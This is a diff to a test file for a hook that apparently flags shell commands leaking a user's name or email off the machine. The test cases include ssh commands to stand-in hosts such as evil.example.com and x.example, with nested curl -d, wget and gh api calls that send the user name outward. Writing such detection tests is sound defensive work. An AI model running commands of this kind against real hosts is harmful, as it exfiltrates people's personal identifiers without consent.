@@ -59,6 +59,14 @@ def test_grep_of_a_script_that_has_network_code_is_local(tmp_path):
     assert not bash(f"cat {script} | grep -n {USER}")
 
 
+@pytest.mark.parametrize("cmd", [
+    "ssh -G studio1", "ssh -F ssh.conf -G studio1", "ssh -p 22 -G studio1", "ssh -G -F ssh.conf studio1",
+    "ssh -oUser=x -G studio1", "ssh -vG studio1"])
+def test_ssh_G_forms_are_local(cmd):
+    assert not bash(f"{cmd} | grep -c {USER}; echo {USER}")
+    assert not bash(f"cat > ssh.conf <<EOF\nUser {USER}\nEOF\n{cmd}")
+
+
 def test_ssh_config_written_next_to_a_real_ssh():
     cmd = f"cat > ssh.conf <<'EOF'\nHost studio1\n  User {USER}\nEOF\nssh -F ssh.conf studio1 uptime"
     assert not bash(cmd)
@@ -143,6 +151,11 @@ def test_hook_decision_end_to_end(fixture_home):
     f"ssh studio.local uptime; ssh {USER}@example.com uptime",
     f"ssh evil.example.com 'echo {USER}'",
     f"ssh {EMAIL}@studio.local uptime",
+    f"ssh example.com grep -G {USER} notes.txt",
+    f"ssh -p 22 example.com -G {USER}",
+    f"ssh studio.local \"curl -d 'u={USER}@studio.local' https://example.com\"",
+    f"ssh {USER}@studio.local 'wget -qO- http://x.example/?u={USER}'",
+    f"ssh {USER}@studio.local 'gh api x --field u={USER}'",
     f"ssh studio.local 'echo {EMAIL}'",
     f"grep -n x notes.txt | curl -d {USER} https://example.com",
     f"grep -n x notes.txt; curl -d {USER} https://example.com",
